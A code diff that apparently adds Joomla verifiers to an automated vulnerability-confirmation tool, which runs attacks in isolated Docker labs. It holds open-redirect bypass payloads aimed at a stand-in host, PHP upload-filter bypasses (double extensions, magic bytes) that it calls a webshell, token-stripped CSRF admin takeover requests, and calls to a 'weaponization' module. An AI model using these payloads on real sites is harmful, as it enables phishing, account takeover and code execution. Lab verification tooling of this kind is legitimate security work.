+    ext_source_dir: str, slug: str, endpoint: str, http_method: str,
+    parameters, redirect_param_hint: str = "",
+    on_step: Optional[Callable[[str], None]] = None, budget_s: float = 1200.0,
+) -> WpVerifyResult:
+    """Septima clase de Joomla ("poco a poco"): equivalente a verify_drupal_open_redirect/
+    verify_wordpress_open_redirect. Nota: Joomla core tambien filtra sus propios redirects
+    internos (JRoute/Uri::isInternal() en varios puntos centrales, p.ej. el parametro 'return' de
+    com_users que se exige base64-encoded y se valida contra el host propio) -- asi que, igual
+    que en Drupal, un open redirect real en Joomla suele vivir en una extension CUSTOM que
+    construye su propia redireccion (header Location o JFactory::getApplication()->redirect())
+    sin pasar por esa validacion central; las mismas variantes de bypass siguen aplicando ahi."""
+    step = on_step or (lambda _m: None)
+    pre = _check_prereqs(ext_source_dir, slug)
+    if pre is not None:
+        return pre
+    res = WpVerifyResult()
+    t0 = time.time()
+
+    redirect_param = redirect_param_hint or _pick_param(parameters, _REDIRECT_HINTS)
+    if not redirect_param:
+        res.detail = "no se identifico el parametro que lleva la URL de destino"
+        res.limitations.append("la verificacion de open redirect necesita saber que parametro "
+                               "lleva la URL de destino; afina 'parameters' en la hipotesis del "
+                               "LLM o pasalo a mano (redirect_param_hint)")
+        return res
+
+    lab = _Lab(_token())
+    try:
+        boot = _bootstrap_joomla_lab(lab, ext_source_dir, slug, step, res, t0, budget_s)
+        if boot is None:
+            return res
+
+        token = _token()
+        evil_host = f"binoracle-lab-redirect-{token}.invalid"
+        targets = [
+            f"https://{evil_host}/pwned", f"//{evil_host}/pwned",
+            f"https:/\\{evil_host}/pwned", f"https:\\\\{evil_host}\\pwned",
+            f"https://trusted.example.com@{evil_host}/pwned",
+            f"https://{evil_host}\\@trusted.example.com/pwned",
+            f" https://{evil_host}/pwned", f"\thttps://{evil_host}/pwned",
+            f"https://{evil_host}#@trusted.example.com/",
+            f"https://trusted.example.com.{evil_host}/pwned",
+            f"///{evil_host}/pwned", f"////{evil_host}/pwned",
+            f"/https://{evil_host}/pwned",
+        ]
+        targets += load_open_redirect_templates(evil_host)
+        m = (http_method or "GET").upper()
+        tried = []
+        confirmed_entry = None
+        for target in targets:
+            payload = dict(parameters) if isinstance(parameters, dict) else dict.fromkeys(parameters or [], "")
+            payload[redirect_param] = target
+            step(f"probando {m} {endpoint} con {redirect_param}={target!r} (sin seguir redirects)...")
+            try:
+                resp = boot.sub_sess.request(m, boot.base_url + endpoint,
+                                   data=payload if m != "GET" else None,
+                                   params=payload if m == "GET" else None, timeout=20,
+                                   allow_redirects=False)
+            except Exception as e:
+                tried.append({"target": target, "error": str(e)})
+                continue
+            location = resp.headers.get("Location", "")
+            is_redirect = resp.status_code in (301, 302, 303, 307, 308)
+            confirmed = is_redirect and _redirect_location_is_external(location, evil_host)
+            tried.append({"target": target, "status": resp.status_code, "location": location,
+                         "confirmado": confirmed})
+            if confirmed:
+                confirmed_entry = tried[-1]
+                break
+        res.evidence.update({
+            "login_bajo_privilegio": boot.sub_user, "login_bajo_privilegio_password": boot.sub_pass,
+            "redirect_param": redirect_param, "dominio_externo_esperado": evil_host,
+            "metodo": m, "endpoint": endpoint, "intentos": tried,
+        })
+
+        if tried:
+            first_e = tried[0]
+            first_body = f"status={first_e.get('status')} location={first_e.get('location','')}"
+            _add_shot(boot, boot.base_url + endpoint, m, first_e.get("status", 0) or 0, first_body,
+                      "Petición de control — open redirect (respuesta base)")
+        if confirmed_entry:
+            res.verified = True
+            res.ok = True
+            res.evidence["status_code_respuesta"] = confirmed_entry["status"]
+            res.evidence["location_recibida"] = confirmed_entry["location"]
+            res.evidence["url_externa_ganadora"] = confirmed_entry["target"]
+            res.detail = (f"OPEN REDIRECT confirmado: la peticion con {redirect_param}="
+                          f"{confirmed_entry['target']!r} produjo un {confirmed_entry['status']} "
+                          f"con Location={confirmed_entry['location']!r}")
+            step("VERIFICADO: Location contiene el dominio externo enviado.")
+            _add_shot(boot, boot.base_url + endpoint, m, confirmed_entry["status"],
+                      f"Location: {confirmed_entry['location']}",
+                      f"VERIFICADO — open redirect a {evil_host}", highlight=evil_host)
+        else:
+            res.ok = True
+            res.detail = (f"se probaron {len(tried)} variantes de bypass para {redirect_param} y "
+                          f"ninguna produjo un redirect con '{evil_host}' en Location")
+            if tried:
+                first = tried[0]
+                res.evidence["respuesta_cuerpo_recorte"] = (
+                    f"status={first.get('status')} location={first.get('location')!r}")
+        res.evidence["screenshots"] = boot.shots
+        return res
+    except subprocess.TimeoutExpired as e:
+        res.detail = f"timeout de infraestructura: {e}"
+        return res
+    except Exception as e:
+        res.detail = f"error inesperado: {e}"
+        return res
+    finally:
+        _boot_wep = locals().get("boot")
+        if _boot_wep is not None and res.verified and not res.evidence.get("weaponization"):
+            try:
+                from .weaponize import run_weaponization
+                _wep = run_weaponization(_boot_wep, res, step=step)
+                if _wep and _wep.get("technique") not in ("not_applicable", "error", None, ""):
+                    res.evidence["weaponization"] = _wep
+            except Exception:
+                pass
+        step("desmontando el laboratorio (contenedores/red)...")
+        lab.teardown()
+
+
+def verify_joomla_file_upload(
+    ext_source_dir: str, slug: str, endpoint: str, http_method: str,
+    parameters, file_param_hint: str = "",
+    on_step: Optional[Callable[[str], None]] = None, budget_s: float = 1200.0,
+) -> WpVerifyResult:
+    """Octava clase de Joomla: equivalente a verify_drupal_file_upload/
+    verify_wordpress_file_upload. Busca el fichero subido en TODO el webroot (ver
+    find_in_webroot en _Lab) en vez de una unica carpeta fija -- a diferencia de Drupal (siempre
+    sites/default/files para 'public://'), Joomla no tiene un unico destino para cualquier
+    subida: el media manager por defecto usa 'images/' (opcion global de com_media), pero una
+    extension vulnerable puede escribir en su propia carpeta bajo media/<slug>/ o en cualquier
+    otra ruta del webroot -- se asume esto ultimo y se busca ancho en vez de estrecho. El resto
+    de la logica (magic bytes, doble extension, aritmetica ejecutada) es igual que en
+    Drupal/WordPress. Nota (supuesto NO verificado en vivo en este desarrollo, a diferencia del
+    resto de la prueba): no se confirmo si la imagen oficial 'joomla:5-apache' trae, dentro de
+    images/, un .htaccess que niegue ejecucion de PHP como el que Drupal SI trae por defecto en
+    sites/*/files -- si no lo trae, un .php subido ahi se ejecutaria sin necesitar ninguna
+    configuracion debil adicional del Apache objetivo; si lo trae, aplican las mismas variantes
+    de bypass que para Drupal. Se deja la bateria completa en cualquier caso porque el rigor de
+    la prueba (verified SOLO si el PHP se ejecuta de verdad) no depende de esa suposicion."""
+    step = on_step or (lambda _m: None)
+    pre = _check_prereqs(ext_source_dir, slug)
+    if pre is not None:
+        return pre
+    res = WpVerifyResult()
+    t0 = time.time()
+
+    file_param = file_param_hint or _pick_param(parameters, _FILE_UPLOAD_HINTS)
+    if not file_param:
+        res.detail = "no se identifico el parametro (campo de formulario) del fichero subido"
+        res.limitations.append("la verificacion de file-upload necesita saber que campo lleva el "
+                               "fichero; afina 'parameters' en la hipotesis del LLM o pasalo a "
+                               "mano (file_param_hint)")
+        return res
+
+    lab = _Lab(_token())
+    try:
+        boot = _bootstrap_joomla_lab(lab, ext_source_dir, slug, step, res, t0, budget_s)
+        if boot is None:
+            return res
+
+        m = (http_method or "POST").upper()
+        variants = [
+            ("binoracle_{t}.php", b"", "image/jpeg"), ("binoracle_{t}.php.jpg", b"", "image/jpeg"),
+            ("binoracle_{t}.phtml", b"", "image/jpeg"), ("binoracle_{t}.php5", b"", "image/jpeg"),
+            ("binoracle_{t}.php7", b"", "image/jpeg"), ("binoracle_{t}.php3", b"", "image/jpeg"),
+            ("binoracle_{t}.pht", b"", "image/jpeg"), ("binoracle_{t}.phar", b"", "application/octet-stream"),
+            ("binoracle_{t}.pHp", b"", "image/jpeg"), ("binoracle_{t}.jpg.php", b"", "image/jpeg"),
+            ("binoracle_{t}.php;.jpg", b"", "image/jpeg"),
+            ("binoracle_{t}.jpg", b"GIF89a;", "image/gif"),
+            ("binoracle_{t}.jpg", b"\xff\xd8\xff\xe0", "image/jpeg"),
+            ("binoracle_{t}.png", b"\x89PNG\r\n\x1a\n", "image/png"),
+        ]
+        other_params = {k: v for k, v in (dict(parameters) if isinstance(parameters, dict)
+                                          else dict.fromkeys(parameters or [], "")).items()
+                        if k != file_param}
+        res.evidence.update({
+            "login_bajo_privilegio": boot.sub_user, "login_bajo_privilegio_password": boot.sub_pass,
+            "file_param": file_param, "metodo": m, "endpoint": endpoint,
+        })
+
+        found = False
+        tried = []
+        first_resp_captured = False
+        for tmpl, magic, content_type in variants:
+            token = _token()
+            fname = tmpl.format(t=token)
+            a, b = secrets.randbelow(8000) + 1000, secrets.randbelow(8000) + 1000
+            expected = a + b
+            php_payload = magic + f"<?php echo {a}+{b}; ?>".encode()
+            step(f"subiendo '{fname}' con {file_param} (magic bytes={magic!r})...")
+            try:
+                resp = boot.sub_sess.request(
+                    m, boot.base_url + endpoint, data=other_params,
+                    files={file_param: (fname, php_payload, content_type)}, timeout=20)
+            except Exception as e:
+                tried.append({"filename": fname, "error_subida": str(e)})
+                continue
+            if not first_resp_captured:
+                res.evidence["respuesta_muestra_primer_intento"] = (resp.text or "")[:500]
+                first_resp_captured = True
+                _add_shot(boot, boot.base_url + endpoint, m, resp.status_code, resp.text or "",
+                       "petición subida de fichero — control", highlight="")
+            found_path = lab.find_in_webroot(token)
+            entry = {"filename": fname, "status_subida": resp.status_code,
+                    "encontrado_en_contenedor": found_path}
+            if not found_path:
+                tried.append(entry)
+                continue
+            rel = found_path.replace("/var/www/html", "", 1)
+            candidate_url = boot.base_url + rel
+            entry["url_publica"] = candidate_url
+            step(f"'{fname}' se guardo en {found_path}; pidiendolo directo para ver si se EJECUTA...")
+            try:
+                import requests as _requests
+                r2 = _requests.get(candidate_url, timeout=15)
+            except Exception as e:
+                entry["error_peticion_directa"] = str(e)
+                tried.append(entry)
+                continue
+            pattern = re.compile(rf"(?<!\d){expected}(?!\d)")
+            executed = bool(pattern.search(r2.text or ""))
+            entry["status_peticion_directa"] = r2.status_code
+            entry["suma_esperada"] = expected
+            entry["suma_presente"] = executed
+            tried.append(entry)
+            if executed:
+                found = True
+                res.evidence["filename_ganador"] = fname
+                res.evidence["url_publica_ganadora"] = candidate_url
+                res.evidence["status_code_respuesta"] = r2.status_code
+                res.evidence["respuesta_cuerpo_recorte"] = (r2.text or "")[:500]
+                step(f"VERIFICADO: {candidate_url} devolvio {expected} (={a}+{b}) -- el fichero "
+                     f"subido se EJECUTA como PHP.")
+                _add_shot(boot, candidate_url, "GET", r2.status_code, r2.text or "",
+                          f"VERIFICADO — webshell ejecutada en {fname}, suma={expected}", highlight=str(expected))
+                break
+        res.evidence["intentos"] = tried
+        if found:
+            res.verified = True
+            res.ok = True
+            res.detail = (f"FILE UPLOAD confirmado: '{res.evidence['filename_ganador']}' se "
+                          f"subio via {file_param} y se EJECUTO como PHP al pedirlo en "
+                          f"{res.evidence['url_publica_ganadora']}")
+        else:
+            res.ok = True
+            res.detail = (f"se probaron {len(tried)} variantes de nombre/extension/magic-bytes y "
+                          f"ninguna produjo un fichero que se ejecutara como PHP -- el "
+                          f"file-upload no se confirmo")
+        res.evidence["screenshots"] = boot.shots
+        return res
+    except subprocess.TimeoutExpired as e:
+        res.detail = f"timeout de infraestructura: {e}"
+        return res
+    except Exception as e:
+        res.detail = f"error inesperado: {e}"
+        return res
+    finally:
+        _boot_wep = locals().get("boot")
+        if _boot_wep is not None and res.verified and not res.evidence.get("weaponization"):
+            try:
+                from .weaponize import run_weaponization
+                _wep = run_weaponization(_boot_wep, res, step=step)
+                if _wep and _wep.get("technique") not in ("not_applicable", "error", None, ""):
+                    res.evidence["weaponization"] = _wep
+            except Exception:
+                pass
+        step("desmontando el laboratorio (contenedores/red)...")
+        lab.teardown()
+
+
+def verify_joomla_csrf(
+    ext_source_dir: str, slug: str, endpoint: str, http_method: str,
+    parameters, email_param_hint: str = "", pass_param_hint: str = "",
+    on_step: Optional[Callable[[str], None]] = None, budget_s: float = 1200.0,
+) -> WpVerifyResult:
+    """Novena clase de Joomla: equivalente a verify_drupal_csrf/verify_wordpress_csrf. Mismo
+    self-CSRF (el admin ataca su propia cuenta), pero a diferencia de Drupal (uid=1 siempre) el
+    admin de Joomla NO tiene un ID fijo -- se usa `boot.admin_id`, leido por SQL directo en
+    _bootstrap_joomla_lab, nunca un "1" asumido. Se quita cualquier campo que luzca a token
+    anti-CSRF Joomla (el hash hex de 32 caracteres cuyo NOMBRE, no el valor, varia por sesion --
+    ver _joomla_login) ademas de nonce/token/csrf genericos -- si el endpoint real exige ese
+    campo (parte del formulario Joomla estandar), esta peticion desnuda falla honestamente en vez
+    de fingir un resultado."""
+    step = on_step or (lambda _m: None)
+    pre = _check_prereqs(ext_source_dir, slug)
+    if pre is not None:
+        return pre
+    res = WpVerifyResult()
+    t0 = time.time()
+
+    email_p = email_param_hint or _pick_param(parameters, _EMAIL_HINTS)
+    pass_p = pass_param_hint or _pick_param(parameters, _PASS_HINTS)
+    if not (email_p or pass_p):
+        res.detail = "no se identifico un parametro de email ni de password en la hipotesis"
+        res.limitations.append("la verificacion de CSRF (self-targeting) necesita un parametro "
+                               "de email o de password; afina 'parameters' en la hipotesis del "
+                               "LLM o pasalos a mano")
+        return res
+
+    lab = _Lab(_token())
+    try:
+        boot = _bootstrap_joomla_lab(lab, ext_source_dir, slug, step, res, t0, budget_s)
+        if boot is None:
+            return res
+        if boot.admin_sess is None:
+            res.detail = ("no se pudo autenticar como admin con su password original -- no se "
+                          "puede simular el self-CSRF sin esa sesion")
+            return res
+
+        m = (http_method or "POST").upper()
+        payload = dict(parameters) if isinstance(parameters, dict) else dict.fromkeys(parameters or [], "")
+        for k in list(payload.keys()):
+            if (re.fullmatch(r"[a-f0-9]{32}", k) or
+                    any(h in k.lower() for h in ("nonce", "token", "csrf"))):
+                del payload[k]
+        new_email = f"csrf-takeover-{_token()}@binoracle-lab.invalid" if email_p else None
+        new_pass = secrets.token_urlsafe(10) + "A1!" if pass_p else None
+        if email_p:
+            payload[email_p] = new_email
+        if pass_p:
+            payload[pass_p] = new_pass
+        id_p = _pick_param(parameters, _ID_HINTS)
+        if id_p:
+            payload[id_p] = boot.admin_id   # admin real -- leido por SQL, nunca asumido
+
+        headers_base = {"Origin": "https://binoracle-csrf-lab.invalid",
+                        "Referer": "https://binoracle-csrf-lab.invalid/evil-page.html"}
+        res.evidence.update({
+            "admin_user": boot.admin_user, "admin_password_original": boot.admin_pass,
+            "admin_id": boot.admin_id, "payload_forjado": payload,
+            "origin_ficticio": headers_base["Origin"], "metodo": m, "endpoint": endpoint,
+        })
+
+        def check_effect():
+            if new_pass:
+                sess = _joomla_login(boot.base_url, boot.admin_user, new_pass)
+                return sess is not None
+            if new_email:
+                actual_email = lab.mysql_query(
+                    f"SELECT email FROM joom_users WHERE id={boot.admin_id};")
+                return actual_email == new_email
+            return False
+
+        import json as _json_mod
+        delivery_attempts = [
+            ("form-encoded (formulario real)", lambda: boot.admin_sess.request(
+                m, boot.base_url + endpoint, data=payload if m != "GET" else None,
+                params=payload if m == "GET" else None, headers=headers_base, timeout=20)),
+            ("JSON (application/json)", lambda: boot.admin_sess.request(
+                m, boot.base_url + endpoint, json=payload,
+                headers={**headers_base, "Content-Type": "application/json"}, timeout=20)),
+            ("JSON via text/plain (bypass de preflight)", lambda: boot.admin_sess.request(
+                m, boot.base_url + endpoint, data=_json_mod.dumps(payload),
+                headers={**headers_base, "Content-Type": "text/plain"}, timeout=20)),
+        ]
+        confirmed = False
+        delivery_tried = []
+        for label, send_fn in delivery_attempts:
+            step(f"enviando la peticion forjada -- {label}, sesion del admin, SIN token, "
+                 f"Origin/Referer externo ficticio...")
+            try:
+                resp = send_fn()
+                status = resp.status_code
+            except Exception as e:
+                delivery_tried.append({"modo": label, "error": str(e)})
+                continue
+            if not boot.shots:
+                _add_shot(boot, boot.base_url + endpoint, m, status,
+                          resp.text if hasattr(resp, "text") else "",
+                          f"petición CSRF forjada — {label}")
+            ok_effect = check_effect()
+            delivery_tried.append({"modo": label, "status": status, "efecto_confirmado": ok_effect})
+            if ok_effect:
+                confirmed = True
+                res.evidence["modo_entrega_ganador"] = label
+                res.evidence["status_code_respuesta"] = status
+                _add_shot(boot, boot.base_url + endpoint, m, status,
+                          "CSRF confirmado — efecto real tras peticion sin token",
+                          f"VERIFICADO — CSRF ({label})")
+                break
+        res.evidence["intentos_entrega"] = delivery_tried
+        if new_pass:
+            res.evidence["segundo_login_password_nueva"] = confirmed
+        elif new_email:
+            res.evidence["email_esperado"] = new_email
+
+        if confirmed:
+            res.verified = True
+            res.ok = True
+            res.detail = (f"CSRF confirmado ({res.evidence['modo_entrega_ganador']}): una "
+                          f"peticion SIN token, con Origin/Referer externo ficticio, usando la "
+                          f"sesion YA autenticada del admin, cambio de verdad su propia cuenta")
+            step(f"VERIFICADO: CSRF confirmado ({res.evidence['modo_entrega_ganador']}).")
+        else:
+            res.ok = True
+            res.detail = (f"se probaron {len(delivery_tried)} formas de entrega y en ninguna se "
+                          f"confirmo el efecto -- el CSRF no se confirmo")
+        res.evidence["screenshots"] = boot.shots
+        return res
+    except subprocess.TimeoutExpired as e:
+        res.detail = f"timeout de infraestructura: {e}"
+        return res
+    except Exception as e:
+        res.detail = f"error inesperado: {e}"
+        return res
+    finally:
+        _boot_wep = locals().get("boot")
+        if _boot_wep is not None and res.verified and not res.evidence.get("weaponization"):
+            try:
+                from .weaponize import run_weaponization
+                _wep = run_weaponization(_boot_wep, res, step=step)
+                if _wep and _wep.get("technique") not in ("not_applicable", "error", None, ""):
+                    res.evidence["weaponization"] = _wep
+            except Exception:
+                pass
+        step("desmontando el laboratorio (contenedores/red)...")
+        lab.teardown()
+
+
+def verify_joomla_exposure(
+    ext_source_dir: Optional[str], slug: Optional[str], endpoint: str,
+    http_method: str, confirm_string: str = "", on_step=None, budget_s: float = 1200.0,
+    parameters=None,
+) -> "WpVerifyResult":
+    """Equivalente Joomla de verify_drupal_exposure: verifica que un endpoint (p.ej.
+    /installation/index.php) sigue ACCESIBLE en un Joomla YA instalado, cuando deberia
+    auto-bloquearse tras la instalacion (CVEs tipicos: 'installer expuesto' permite
+    re-configurar la BD, o un XSS reflejado en algun paso del wizard -- parameters+
+    confirm_string para verificar el reflejo). Funciona con extensiones (ext_source_dir+slug) o
+    solo con Joomla core (ambos None). DELIBERADAMENTE standalone -- igual que
+    verify_drupal_exposure NO levanta un _DrupalLabSession completo, esta funcion tampoco levanta
+    un _JoomlaLabSession (no hace falta usuario de bajo privilegio ni login para esta prueba,
+    solo instalar y pedir el endpoint directamente)."""
+    step = on_step or (lambda _m: None)
+    res = WpVerifyResult()
+
+    if not _docker_daemon_ok():
+        res.available = False
+        res.detail = "sin daemon Docker alcanzable"
+        return res
+    if not confirm_string:
+        res.detail = "verify_joomla_exposure necesita confirm_string para confirmar el acceso"
+        return res
+
+    _has_ext = bool(ext_source_dir and slug and
+                    os.path.isdir(os.path.join(ext_source_dir, slug)))
+
+    lab = _Lab(_token())
+    try:
+        root_pw, db_pw = secrets.token_urlsafe(16), secrets.token_urlsafe(16)
+        admin_user, admin_pass = "binoracleadmin", secrets.token_urlsafe(12) + "A1!"
+
+        step("levantando laboratorio Joomla+MySQL aislado en Docker (red propia)...")
+        lab.setup_network()
+        lab.start_mysql(root_pw, db_pw)
+        if not lab.mysql_ready(db_pw):
+            res.detail = "MySQL no respondio a tiempo"
+            res.logs.append("docker logs (mysql):\n" + lab.logs_tail(lab.mysql))
+            return res
+
+        step("MySQL listo; arrancando Joomla (instalacion desatendida oficial)...")
+        port = lab.start_joomla(db_pw, admin_user, admin_pass, "admin@binoracle-lab.invalid",
+                                "Binoracle Admin")
+        if not port:
+            res.detail = "no se pudo publicar el puerto de Joomla"
+            res.logs.append("docker logs (joomla):\n" + lab.logs_tail(lab.joomla))
+            return res
+        if not lab.install_ready():
+            res.detail = "la instalacion desatendida de Joomla no termino a tiempo"
+            res.logs.append("docker logs (joomla):\n" + lab.logs_tail(lab.joomla))
+            return res
+        if not lab.http_ready(port):
+            res.detail = "Joomla no respondio a tiempo"
+            res.logs.append("docker logs (joomla):\n" + lab.logs_tail(lab.joomla))
+            return res
+        base_url = f"http://{_lab_host()}:{port}"
+        step(f"Joomla listo e instalado en {base_url}...")
+
+        if _has_ext:
+            step(f"copiando la extension ({slug}) y activandola...")
+            if not lab.install_extension(ext_source_dir, slug):
+                res.detail = "no se pudo instalar la extension en el laboratorio"
+                return res
+            lab.mysql_query(f"UPDATE joom_extensions SET enabled=1 WHERE element='{slug}';")
+
+        m = (http_method or "GET").upper()
+        ep = endpoint or "/installation/index.php"
+        url = base_url.rstrip("/") + ep
+        _params_dict = parameters if isinstance(parameters, dict) else (
+            dict.fromkeys(parameters or [], "") if parameters else {})
+        step(f"probando acceso a {ep} en Joomla instalado (confirm_string={confirm_string!r})...")
+        import requests as _rq
+        import requests.exceptions as _rqe
+        try:
+            resp = _rq.request(
+                m, url, allow_redirects=True, timeout=20, verify=False,
+                data=_params_dict if m != "GET" and _params_dict else None,
+                params=_params_dict if m == "GET" and _params_dict else None)
+            body = resp.text or ""
+            step(f"respuesta: HTTP {resp.status_code}, {len(body)}B")
+            _cs_lower = (confirm_string or "").lower()
+            _cs_in_body = _cs_lower in body.lower()
+            _body_escaped = body.replace("&lt;", "<").replace("&gt;", ">").replace("&amp;", "&").replace("&#039;", "'").replace("&quot;", '"')
+            _cs_unescaped = _cs_lower in _body_escaped.lower() and "&lt;" + _cs_lower[:3] not in body.lower()
+            if _cs_in_body or _cs_unescaped:
+                res.verified = True
+                res.ok = True
+                res.confidence = "confirmed"
+                res.detail = (f"confirm_string {confirm_string!r} encontrado en {ep} "
+                              f"(HTTP {resp.status_code}) — el instalador está accesible "
+                              f"en un Joomla ya instalado")
+                res.evidence.update({
+                    "endpoint": ep, "http_status": resp.status_code,
+                    "confirm_string": confirm_string, "body_excerpt": body[:500],
+                })
+            else:
+                res.detail = (f"confirm_string {confirm_string!r} no encontrado en {ep} "
+                              f"(HTTP {resp.status_code})")
+                res.evidence["body_excerpt"] = body[:300]
+        except _rqe.RequestException as e:
+            res.detail = f"error HTTP al acceder a {ep}: {e}"
+    finally:
+        lab.teardown()
+    return res
 
 
 # ---------------------------------------------------------------------------------------------
